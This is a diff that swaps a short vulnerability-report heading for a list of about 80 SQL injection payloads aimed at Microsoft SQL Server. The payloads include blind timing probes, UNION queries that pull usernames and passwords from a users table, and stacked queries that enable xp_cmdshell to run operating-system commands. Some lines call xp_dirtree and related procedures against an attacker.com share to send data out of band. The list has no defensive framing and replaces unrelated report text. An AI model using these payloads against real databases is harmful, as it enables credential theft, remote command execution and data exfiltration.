@@ -1,3 +1,83 @@
-Improper Authorization Leading to User Identity Manipulation in Sandbox Model Creation
-
-Lack of rate limiting
+' AND DB_NAME() IS NOT NULL WAITFOR DELAY '0:0:5'--
+' AND SYSTEM_USER IS NOT NULL WAITFOR DELAY '0:0:5'--
+' AND @@version LIKE '%Microsoft%' WAITFOR DELAY '0:0:5'--
+' AND 1=CONVERT(int,@@version)--
+' AND 1=CAST(@@version AS INT)--
+' AND 1=(SELECT 1/0)--
+' AND (SELECT COUNT(*) FROM sys.tables)>0--
+' AND ASCII(SUBSTRING((SELECT TOP 1 name FROM sys.tables),1,1))>64--
+' ORDER BY 1--
+' ORDER BY 2--
+' ORDER BY 3--
+' ORDER BY 4--
+' ORDER BY 5--
+' UNION SELECT NULL--
+' UNION SELECT NULL,NULL--
+' UNION SELECT NULL,NULL,NULL--
+' UNION SELECT NULL,NULL,NULL,NULL--
+' UNION SELECT DB_NAME(),NULL,NULL--
+' UNION SELECT SYSTEM_USER,NULL,NULL--
+' UNION SELECT @@version,NULL,NULL--
+' UNION SELECT name,NULL,NULL FROM sys.databases--
+' UNION SELECT name,NULL,NULL FROM sys.tables--
+' UNION SELECT table_name,NULL,NULL FROM information_schema.tables--
+' UNION SELECT column_name,NULL,NULL FROM information_schema.columns--
+' UNION SELECT column_name,NULL,NULL FROM information_schema.columns WHERE table_name='users'--
+' UNION SELECT username,NULL,NULL FROM users--
+' UNION SELECT password,NULL,NULL FROM users--
+' UNION SELECT username,password,NULL FROM users--
+' UNION SELECT username+':'+password,NULL,NULL FROM users--
+' UNION SELECT TOP 1 name,NULL,NULL FROM sys.tables--
+' UNION SELECT TOP 1 column_name,NULL,NULL FROM information_schema.columns--
+' UNION SELECT TOP 1 username,NULL,NULL FROM users--
+' UNION SELECT TOP 1 password,NULL,NULL FROM users--
+'; SELECT @@version--
+'; SELECT DB_NAME()--
+'; SELECT SYSTEM_USER--
+'; SELECT user_name()--
+'; SELECT IS_SRVROLEMEMBER('sysadmin')--
+'; SELECT IS_MEMBER('db_owner')--
+'; SELECT name FROM sys.databases--
+'; SELECT name FROM sys.tables--
+'; SELECT table_name FROM information_schema.tables--
+'; SELECT column_name FROM information_schema.columns--
+'; EXEC sp_configure 'show advanced options',1;--
+'; RECONFIGURE;--
+'; EXEC sp_configure 'xp_cmdshell',1;--
+'; RECONFIGURE;--
+'; EXEC xp_cmdshell 'whoami'--
+'; EXEC xp_cmdshell 'dir C:\'--
+'; EXEC xp_cmdshell 'type C:\Windows\win.ini'--
+'; EXEC xp_cmdshell 'ipconfig'--
+'; EXEC xp_cmdshell 'net user'--
+'; EXEC xp_cmdshell 'net localgroup administrators'--
+'; EXEC master..xp_dirtree '\\attacker.com\test'--
+'; EXEC master..xp_fileexist '\\attacker.com\test'--
+'; EXEC master..xp_subdirs '\\attacker.com\test'--
+' AND (SELECT TOP 1 name FROM sys.tables)='users'--
+' AND (SELECT COUNT(*) FROM sys.tables)>5--
+' AND ASCII(SUBSTRING((SELECT TOP 1 name FROM sys.tables),1,1))>77--
+' AND ASCII(SUBSTRING((SELECT TOP 1 username FROM users),1,1))>97--
+' AND ASCII(SUBSTRING((SELECT TOP 1 password FROM users),1,1))>97--
+') UNION SELECT @@version--
+')) UNION SELECT @@version--
+'))) UNION SELECT @@version--
+1 UNION SELECT @@version--
+1 UNION SELECT DB_NAME()--
+1; SELECT @@version--
+1; SELECT DB_NAME()--
+1; SELECT SYSTEM_USER--
+' UNION SELECT @@version-- -
+' UNION SELECT @@version#
+'/**/UNION/**/SELECT/**/@@version,NULL,NULL--
+' UNION ALL SELECT @@version,NULL,NULL--
+' UNION ALL SELECT DB_NAME(),NULL,NULL--
+' UNION ALL SELECT SYSTEM_USER,NULL,NULL--
+%27%20UNION%20SELECT%20@@version,NULL,NULL--
+%27%3B%20SELECT%20DB_NAME()--
+%27%20AND%201=1--
+%27%20AND%201=2--
+' OR 1=1;--
+' OR 1=1; WAITFOR DELAY '0:0:5'--
+' AND 1=1; SELECT @@version--
+' AND 1=1; EXEC xp_cmdshell 'whoami'--
